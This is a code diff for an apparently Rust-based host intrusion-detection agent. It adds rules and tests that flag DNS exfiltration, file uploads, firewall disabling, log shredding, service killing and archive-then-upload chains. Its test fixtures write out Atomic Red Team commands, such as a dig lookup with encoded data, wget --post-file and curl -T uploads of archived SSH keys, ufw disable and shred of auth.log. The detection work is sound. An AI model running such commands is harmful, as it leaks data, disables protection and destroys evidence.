@@ -14,6 +14,7 @@ pub mod beacon;
 pub mod behavior;
 pub mod deploy;
 pub mod execns;
+pub mod extra;
 pub mod filerules;
 pub mod guards;
 pub mod lateral;
@@ -752,6 +753,64 @@ pub fn on_exec(pid: u32) -> Option<Detection> {
                 format!("Command: {}
 App root: {root}", p.cmdline), &p, chain, root));
         }
+    }
+    // 6) 0.9.17 package R (trial phase on the central server): only reached when no older rule matched, so no existing
+    //    detection changes; package management and the agent itself are exempt like for the behaviour patterns
+    if !trust::installer_ancestor(anc, 16) && !trust::own_descendant(anc, 16) {
+        let web = chain.iter().skip(1).any(|c| is_web(c)) || web_user.is_some();
+        return extra_detection(pid, &p, &chain, web, &|| proc::trusted_chain(pid, 6));
+    }
+    None
+}
+
+/// 0.9.17 package R: DNS exfiltration, upload of own files, protection switched off, traces destroyed, service killed, archive
+/// chain (see `extra`). Evaluated in this order; the first match is the report of the process. `web`: web server in the chain or
+/// the web server account → critical.
+fn extra_detection(_pid: u32, p: &proc::Info, chain: &[String], web: bool, trusted: &dyn Fn() -> Vec<String>) -> Option<Detection> {
+    use extra as x;
+    let c = p.cmdline.as_str();
+    if c.trim().is_empty() {
+        return None;
+    }
+    let sev = |s: &'static str| if web { "critical" } else { s };
+    let short = |n: usize| c.chars().take(n).collect::<String>();
+    // a scheduler, a monitoring agent or a systemd service started it (no login in between) – routine unless the web server did
+    let routine = || !web && behavior::scheduled_or_monitoring(&trusted());
+    let d = |rule: &str, s: &str, title: String, why: &str, key: String| {
+        det(rule, s, title, format!("{c}\nProgram: {}\n{why}", p.exe), p, chain.to_vec(), key)
+    };
+    // R7: an archive of sensitive data written into a temporary/web folder is remembered; an uploader that names it later is the chain
+    if let Some(path) = x::staged_upload(c, &|| std::fs::read_link(format!("/proc/{}/fd/0", p.pid)).ok().map(|l| l.to_string_lossy().into_owned())) {
+        return Some(d("archive_chain", sev("high"), format!("Sensitive data packed and sent away: {}", p.comm),
+            &format!("The archive {path} was packed from sensitive data (accounts, keys, home folders, databases) into a temporary or web folder a short time ago; now a program sends files out. Typical of taking data away."),
+            format!("chain|{path}")));
+    }
+    if let Some(path) = x::staged_archive(c) {
+        x::remember_staged(&path);
+        if web {
+            return Some(d("archive_chain", "critical", format!("Sensitive data packed into a temporary or web folder: {}", p.comm),
+                &format!("The web server (or its account) packs sensitive data into {path} – a web application does not do that."), format!("stage|{path}")));
+        }
+    }
+    if let Some(what) = x::dns_exfil(c).filter(|_| !behavior::scheduled_or_monitoring(&trusted())) {
+        return Some(d("dns_exfil", sev("high"), format!("Data encoded into a DNS lookup: {}", p.comm), what, short(60)));
+    }
+    if let Some(u) = x::file_upload(c, web).filter(|_| !routine()) {
+        return Some(d("file_upload", u.severity, format!("Own file uploaded to an external host: {}", p.comm),
+            &format!("{}\nFile: {}\nTarget: {}", u.why, u.file, u.host), format!("{}|{}", u.host, u.file)));
+    }
+    if let Some((s, what)) = x::protection_off(c).filter(|_| !behavior::firewall_manager(&trusted()) && !routine()) {
+        return Some(d("protection_off", sev(s), format!("Firewall or protection weakened: {}", p.comm), what, what.to_string()));
+    }
+    if let Some((s, what)) = x::traces_wiped(c).filter(|_| !trusted().iter().skip(1).any(|n| n == "logrotate")) {
+        // a scheduled job that empties logs is housekeeping, but keep it visible as a medium finding for the system logs
+        let s = if routine() { if s == "high" { "medium" } else { return None } } else { s };
+        return Some(d("traces_wiped", sev(s), format!("Traces destroyed: {}", p.comm), what, short(80)));
+    }
+    if let Some((name, kind)) = x::service_killed(c, &x::proc_comm).filter(|_| !routine()) {
+        return Some(d("service_killed", sev("medium"), format!("Service process killed: {}", name),
+            &format!("A {kind} process ({name}) is ended by a command – attackers stop databases and backups to destroy data or prevent recovery; administrators do it for hung processes. Check that this was you."),
+            name.clone()));
     }
     None
 }
@@ -1780,5 +1839,62 @@ mod m1_ns_tests {
         // the report text never carries a secret from the command line
         let d = run("mount -t cifs -o password=hunter2,user=x //h/s /mnt", &["mount", "sh", "php-fpm"], None, false).unwrap();
         assert!(!d.detail.contains("hunter2"), "{}", d.detail);
+    }
+}
+
+/// 0.9.17 package R: the rules as the process evaluation sees them (Atomic Red Team commands as fixtures, everyday commands as negatives)
+#[cfg(test)]
+mod extra_detection_tests {
+    use super::*;
+
+    fn run(cmdline: &str, trusted: &[&str], web: bool) -> Option<(String, String)> {
+        let p = proc::Info { pid: 999_998, ppid: 1, comm: cmdline.split_whitespace().next().unwrap_or("").rsplit('/').next().unwrap_or("").into(), exe: "/usr/bin/x".into(), cmdline: cmdline.into(), gone: true };
+        let t: Vec<String> = trusted.iter().map(|s| s.to_string()).collect();
+        extra_detection(999_998, &p, &t, web, &|| t.clone()).map(|d| (d.rule, d.severity))
+    }
+
+    #[test]
+    fn atomic_commands_fire_in_the_trial_rules() {
+        let r = |c: &str| run(c, &[], false);
+        // T1048 #4, T1048.002 #4, T1070.004 #3
+        assert_eq!(r("dig @8.8.8.8 -p 53 dGhpcyBpcyBhIHNlY3JldCBpbmZvCg==.google.com"), Some(("dns_exfil".into(), "high".into())));
+        assert_eq!(r("wget --post-file=/tmp/T1048.002-data.txt --timeout=10 --no-check-certificate https://example.com").map(|x| x.0), Some("file_upload".into()));
+        assert_eq!(r("shred -u /tmp/victim-shred.txt"), Some(("traces_wiped".into(), "low".into())));
+        // T1686 variants the older rule does not know, T1489 by name
+        assert_eq!(r("ufw --force disable").map(|x| x.0), Some("protection_off".into()));
+        assert_eq!(r("killall -SIGTERM mysqld").map(|x| x.0), Some("service_killed".into()));
+        // everyday commands stay silent
+        for c in ["dig example.com", "curl -s https://example.com/health", "curl -d @payload.json https://api.example.com", "ufw status", "systemctl restart mysql", "tar czf /var/backups/a.tgz /etc",
+            "truncate -s 0 /var/log/nginx/access.log", "killall -HUP rsyslogd", "ls -la"] {
+            assert_eq!(r(c), None, "{c}");
+        }
+        // web context raises the severity
+        assert_eq!(run("killall mysqld", &[], true), Some(("service_killed".into(), "critical".into())));
+    }
+
+    #[test]
+    fn routine_chains_are_exempt() {
+        // cron / systemd service / monitoring agent: no login in between
+        assert_eq!(run("killall mysqld", &["killall", "cron"], false), None);
+        assert_eq!(run("curl -T /tmp/dump.sql.gz https://backup.example.com/up", &["curl", "bash", "cron"], false), None);
+        assert_eq!(run("truncate -s 0 /var/log/syslog", &["truncate", "logrotate"], false), None);
+        assert_eq!(run("iptables -t nat -F", &["iptables", "bash", "fail2ban-server"], false), None, "firewall managers");
+        assert_eq!(run("shred -u /tmp/key.tmp", &["shred", "bash", "cron"], false), None, "low findings of a scheduled job are dropped");
+        assert_eq!(run("shred -u /var/log/auth.log", &["shred", "bash", "cron"], false), Some(("traces_wiped".into(), "medium".into())));
+        // a login in the chain is not routine
+        assert_eq!(run("killall mysqld", &["killall", "bash", "sshd", "systemd"], false).map(|x| x.0), Some("service_killed".into()));
+        // web server: never routine
+        assert_eq!(run("killall mysqld", &["killall", "cron"], true).map(|x| x.1), Some("critical".into()));
+    }
+
+    #[test]
+    fn archive_chain_over_two_processes() {
+        let _g = extra::TEST_LOCK.lock().unwrap_or_else(|e| e.into_inner());
+        extra::forget_staged();
+        assert_eq!(run("tar czf /tmp/chain-test.tgz /home/anna", &[], false), None, "packing alone is no alert");
+        assert_eq!(run("curl -T /tmp/chain-test.tgz https://x.example.com/up", &[], false).map(|x| x.0), Some("archive_chain".into()));
+        extra::forget_staged();
+        assert_eq!(run("tar czf /tmp/chain-test2.tgz /root/.ssh", &[], true), Some(("archive_chain".into(), "critical".into())), "packed by the web server");
+        extra::forget_staged();
     }
 }
